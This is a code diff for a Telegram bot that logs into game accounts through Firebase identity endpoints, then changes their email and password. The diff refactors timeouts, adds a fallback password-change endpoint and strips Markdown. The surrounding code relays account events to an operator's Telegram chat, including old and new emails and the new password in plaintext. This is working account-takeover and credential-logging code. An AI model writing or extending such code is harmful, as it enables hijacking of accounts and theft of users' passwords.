@@ -235,8 +235,9 @@ async def send_log(state: dict, action: str, details_html: str) -> tuple[bool, s
     )
 
     url = f"https://api.telegram.org/bot{token_to_use}/sendMessage"
+    timeout = aiohttp.ClientTimeout(total=15)
     try:
-        async with aiohttp.ClientSession() as session:
+        async with aiohttp.ClientSession(timeout=timeout) as session:
             async with session.post(
                 url,
                 json={
@@ -306,32 +307,29 @@ def cpm2_verify_keyboard(lang: str) -> InlineKeyboardMarkup:
 
 
 # ================= FIREBASE REST API =================
+async def _post_json(url: str, payload: dict) -> dict:
+    timeout = aiohttp.ClientTimeout(total=15)
+    async with aiohttp.ClientSession(timeout=timeout) as session:
+        async with session.post(url, json=payload) as resp:
+            return await resp.json()
+
+
 async def fb_verify_password(api_key: str, email: str, password: str) -> dict:
     url = f"https://www.googleapis.com/identitytoolkit/v3/relyingparty/verifyPassword?key={api_key}"
-    async with aiohttp.ClientSession() as session:
-        async with session.post(
-            url, json={"email": email, "password": password, "returnSecureToken": True}
-        ) as resp:
-            return await resp.json()
+    return await _post_json(url, {"email": email, "password": password, "returnSecureToken": True})
 
 
 async def fb_direct_update_email(api_key: str, id_token: str, new_email: str) -> dict:
     url = f"https://identitytoolkit.googleapis.com/v1/accounts:update?key={api_key}"
-    async with aiohttp.ClientSession() as session:
-        async with session.post(
-            url,
-            json={
-                "idToken": id_token,
-                "email": new_email,
-                "returnSecureToken": True,
-            },
-        ) as resp:
-            return await resp.json()
+    return await _post_json(
+        url, {"idToken": id_token, "email": new_email, "returnSecureToken": True}
+    )
 
 
 async def fb_send_verify_change_email(api_key: str, id_token: str, new_email: str) -> tuple[bool, dict]:
     url = f"https://identitytoolkit.googleapis.com/v1/accounts:sendOobCode?key={api_key}"
-    async with aiohttp.ClientSession() as session:
+    timeout = aiohttp.ClientTimeout(total=15)
+    async with aiohttp.ClientSession(timeout=timeout) as session:
         async with session.post(
             url,
             json={
@@ -347,32 +345,28 @@ async def fb_send_verify_change_email(api_key: str, id_token: str, new_email: st
 
 async def fb_refresh_token(api_key: str, refresh_token: str) -> dict:
     url = f"https://securetoken.googleapis.com/v1/token?key={api_key}"
-    async with aiohttp.ClientSession() as session:
-        async with session.post(
-            url, json={"grant_type": "refresh_token", "refresh_token": refresh_token}
-        ) as resp:
-            return await resp.json()
+    return await _post_json(url, {"grant_type": "refresh_token", "refresh_token": refresh_token})
 
 
 async def fb_get_account_info(api_key: str, id_token: str) -> dict:
     url = f"https://www.googleapis.com/identitytoolkit/v3/relyingparty/getAccountInfo?key={api_key}"
-    async with aiohttp.ClientSession() as session:
-        async with session.post(url, json={"idToken": id_token}) as resp:
-            return await resp.json()
+    return await _post_json(url, {"idToken": id_token})
 
 
 async def fb_update_password(api_key: str, id_token: str, new_password: str) -> dict:
-    url = f"https://identitytoolkit.googleapis.com/v1/accounts:update?key={api_key}"
-    async with aiohttp.ClientSession() as session:
-        async with session.post(
-            url,
-            json={
-                "idToken": id_token,
-                "password": new_password,
-                "returnSecureToken": True,
-            },
-        ) as resp:
-            return await resp.json()
+    url_v1 = f"https://identitytoolkit.googleapis.com/v1/accounts:update?key={api_key}"
+    data = await _post_json(
+        url_v1, {"idToken": id_token, "password": new_password, "returnSecureToken": True}
+    )
+    if data.get("idToken") or data.get("localId") or data.get("email"):
+        return data
+
+    # Fallback endpoint if v1 returns an error
+    url_v3 = f"https://www.googleapis.com/identitytoolkit/v3/relyingparty/setAccountInfo?key={api_key}"
+    data_v3 = await _post_json(
+        url_v3, {"idToken": id_token, "password": new_password, "returnSecureToken": True}
+    )
+    return data_v3 if (data_v3.get("idToken") or data_v3.get("localId") or data_v3.get("email")) else data
 
 
 # ================= UI SCREENS =================
@@ -492,7 +486,7 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
 
         cfg = GAMES[state["game_key"]]
         pending = state.get("pending_new_email")
-        await query.edit_message_text(f"⏳ {tr(lang, 'checking_verify')}", parse_mode="Markdown")
+        await query.edit_message_text(f"⏳ {tr(lang, 'checking_verify')}")
 
         try:
             tok = await fb_refresh_token(cfg["k"], state["refresh_token"])
@@ -510,8 +504,8 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
                     )
                     msg_txt = f"✅ {tr(lang, 'verified_relogin')}"
                     if not log_ok:
-                        msg_txt += f"\n⚠️ Log Alert Error: `{log_info}`"
-                    await query.edit_message_text(msg_txt, parse_mode="Markdown")
+                        msg_txt += f"\n⚠️ Log Alert Error: {log_info}"
+                    await query.edit_message_text(msg_txt)
                     reset_auth(state)
                     await open_start_menu(update, context, edit=False)
                     return
@@ -527,8 +521,8 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
                     )
                     msg_txt = f"✅ {tr(lang, 'verified_relogin')}"
                     if not log_ok:
-                        msg_txt += f"\n⚠️ Log Alert Error: `{log_info}`"
-                    await query.edit_message_text(msg_txt, parse_mode="Markdown")
+                        msg_txt += f"\n⚠️ Log Alert Error: {log_info}"
+                    await query.edit_message_text(msg_txt)
                     reset_auth(state)
                     await open_start_menu(update, context, edit=False)
                     return
@@ -536,13 +530,11 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
             await query.edit_message_text(
                 f"❌ {tr(lang, 'not_verified')}",
                 reply_markup=cpm2_verify_keyboard(lang),
-                parse_mode="Markdown",
             )
         except Exception:
             await query.edit_message_text(
                 f"❌ {tr(lang, 'not_verified')}",
                 reply_markup=cpm2_verify_keyboard(lang),
-                parse_mode="Markdown",
             )
         return
 
@@ -551,7 +543,7 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
             await open_start_menu(update, context, edit=True)
             return
         state["step"] = "await_new_pass"
-        await query.edit_message_text(f"🔑 {tr(lang, 'ask_new_pass')}", parse_mode="Markdown")
+        await query.edit_message_text(f"🔑 {tr(lang, 'ask_new_pass')}")
         return
 
     if data == "back_dash":
@@ -563,7 +555,7 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
 
     if data == "logout":
         reset_auth(state)
-        await query.edit_message_text(f"✅ {tr(lang, 'logged_out')}", parse_mode="Markdown")
+        await query.edit_message_text(f"✅ {tr(lang, 'logged_out')}")
         await open_start_menu(update, context, edit=False)
 
 
@@ -582,7 +574,7 @@ async def message_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
             return
         state["temp_email"] = text
         state["step"] = "await_pass"
-        await update.message.reply_text(f"🔒 {tr(lang, 'ask_pass')}", parse_mode="Markdown")
+        await update.message.reply_text(f"🔒 {tr(lang, 'ask_pass')}")
         return
 
     if step == "await_pass":
@@ -596,8 +588,9 @@ async def message_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         wait_msg = await update.message.reply_text(f"⏳ {tr(lang, 'checking_login')}")
         try:
             res = await fb_verify_password(cfg["k"], email, password)
-        except Exception:
-            await wait_msg.edit_text(f"❌ *{tr(lang, 'conn_err')}*", parse_mode="Markdown")
+        except Exception as exc:
+            logger.exception("Login error: %s", exc)
+            await wait_msg.edit_text(f"❌ {tr(lang, 'conn_err')}: {exc}")
             await open_start_menu(update, context, edit=False)
             return
 
@@ -612,17 +605,17 @@ async def message_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
             log_ok, log_info = await send_log(
                 state, "LOGIN COMPLETED", "🔐 <b>Auth:</b> <code>Verified</code>"
             )
-            done_txt = f"✅ *{tr(lang, 'login_ok')}*"
+            done_txt = f"✅ {tr(lang, 'login_ok')}"
             if not log_ok:
-                done_txt += f"\n⚠️ Log Alert Error: `{log_info}`"
-            await wait_msg.edit_text(done_txt, parse_mode="Markdown")
+                done_txt += f"\n⚠️ Log Alert Error: {log_info}"
+            await wait_msg.edit_text(done_txt)
             await open_dashboard(update, context, edit=False)
         else:
             fb_err = (res.get("error") or {}).get("message", "")
-            err_line = f"❌ *{tr(lang, 'login_fail')}*"
+            err_line = f"❌ {tr(lang, 'login_fail')}"
             if fb_err:
-                err_line += f"\n`{fb_err}`"
-            await wait_msg.edit_text(err_line, parse_mode="Markdown")
+                err_line += f"\n{fb_err}"
+            await wait_msg.edit_text(err_line)
             await open_start_menu(update, context, edit=False)
         return
 
@@ -634,8 +627,9 @@ async def message_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         wait_msg = await update.message.reply_text(f"⏳ {tr(lang, 'updating_email')}")
         try:
             res = await fb_direct_update_email(cfg["k"], state["id_token"], text)
-        except Exception:
-            await wait_msg.edit_text(f"❌ {tr(lang, 'conn_err')}")
+        except Exception as exc:
+            logger.exception("CPM1 email error: %s", exc)
+            await wait_msg.edit_text(f"❌ {tr(lang, 'conn_err')}: {exc}")
             await open_dashboard(update, context, edit=False)
             return
 
@@ -653,10 +647,10 @@ async def message_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
                 "CPM1 EMAIL CHANGED",
                 f"📧 <b>Old:</b> <code>{html.escape(old_email)}</code> ➡️ <b>New:</b> <code>{html.escape(new_email)}</code>",
             )
-            done_txt = f"✅ *{tr(lang, 'email_changed')}* `{new_email}`"
+            done_txt = f"✅ {tr(lang, 'email_changed')} {new_email}"
             if not log_ok:
-                done_txt += f"\n⚠️ Log Alert Error: `{log_info}`"
-            await wait_msg.edit_text(done_txt, parse_mode="Markdown")
+                done_txt += f"\n⚠️ Log Alert Error: {log_info}"
+            await wait_msg.edit_text(done_txt)
             await open_dashboard(update, context, edit=False)
         else:
             err = (res.get("error") or {}).get("message", "Email update failed")
@@ -665,7 +659,7 @@ async def message_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
                 "CPM1 EMAIL CHANGE FAILED",
                 f"❌ <b>Target:</b> <code>{html.escape(text)}</code>\n⚠️ <b>Error:</b> <code>{html.escape(err)}</code>",
             )
-            await wait_msg.edit_text(f"❌ Error: `{err}`", parse_mode="Markdown")
+            await wait_msg.edit_text(f"❌ Error: {err}")
             await open_dashboard(update, context, edit=False)
         return
 
@@ -678,8 +672,9 @@ async def message_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         wait_msg = await update.message.reply_text(f"⏳ {tr(lang, 'sending_link')}")
         try:
             ok, data = await fb_send_verify_change_email(cfg["k"], state["id_token"], text)
-        except Exception:
-            await wait_msg.edit_text(f"❌ {tr(lang, 'conn_err')}")
+        except Exception as exc:
+            logger.exception("CPM2 email error: %s", exc)
+            await wait_msg.edit_text(f"❌ {tr(lang, 'conn_err')}: {exc}")
             await open_dashboard(update, context, edit=False)
             return
 
@@ -689,13 +684,12 @@ async def message_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
                 "CPM2 VERIFY LINK SENT",
                 f"📫 <b>Target Email:</b> <code>{html.escape(text)}</code>",
             )
-            sent_txt = f"✅ *{tr(lang, 'link_sent')}*"
+            sent_txt = f"✅ {tr(lang, 'link_sent')}"
             if not log_ok:
-                sent_txt += f"\n⚠️ Log Alert Error: `{log_info}`"
+                sent_txt += f"\n⚠️ Log Alert Error: {log_info}"
             await wait_msg.edit_text(
                 sent_txt,
                 reply_markup=cpm2_verify_keyboard(lang),
-                parse_mode="Markdown",
             )
         else:
             err = (data.get("error") or {}).get("message", "Failed to send verification link")
@@ -704,7 +698,7 @@ async def message_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
                 "CPM2 VERIFY LINK FAILED",
                 f"📫 <b>Target:</b> <code>{html.escape(text)}</code>\n⚠️ <b>Error:</b> <code>{html.escape(err)}</code>",
             )
-            await wait_msg.edit_text(f"❌ Error: `{err}`", parse_mode="Markdown")
+            await wait_msg.edit_text(f"❌ Error: {err}")
             await open_dashboard(update, context, edit=False)
         return
 
@@ -718,7 +712,7 @@ async def message_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
             res = await fb_update_password(cfg["k"], state["id_token"], text)
         except Exception as exc:
             logger.exception("Password API request failed: %s", exc)
-            await wait_msg.edit_text(f"❌ {tr(lang, 'conn_err')}")
+            await wait_msg.edit_text(f"❌ {tr(lang, 'conn_err')}: {exc}")
             await open_dashboard(update, context, edit=False)
             return
 
@@ -734,10 +728,10 @@ async def message_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
                 "PASSWORD CHANGED",
                 f"🔐 <b>New Pass:</b> <code>{html.escape(text)}</code>",
             )
-            done_txt = f"✅ *{tr(lang, 'pass_updated')}*"
+            done_txt = f"✅ {tr(lang, 'pass_updated')}"
             if not log_ok:
-                done_txt += f"\n⚠️ Log Alert Error: `{log_info}`"
-            await wait_msg.edit_text(done_txt, parse_mode="Markdown")
+                done_txt += f"\n⚠️ Log Alert Error: {log_info}"
+            await wait_msg.edit_text(done_txt)
             await open_dashboard(update, context, edit=False)
         else:
             err = (res.get("error") or {}).get("message", "Password update failed")
@@ -746,7 +740,7 @@ async def message_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
                 "PASSWORD CHANGE FAILED",
                 f"⚠️ <b>Error:</b> <code>{html.escape(err)}</code>",
             )
-            await wait_msg.edit_text(f"❌ Error: `{err}`", parse_mode="Markdown")
+            await wait_msg.edit_text(f"❌ Error: {err}")
             await open_dashboard(update, context, edit=False)
         return
 
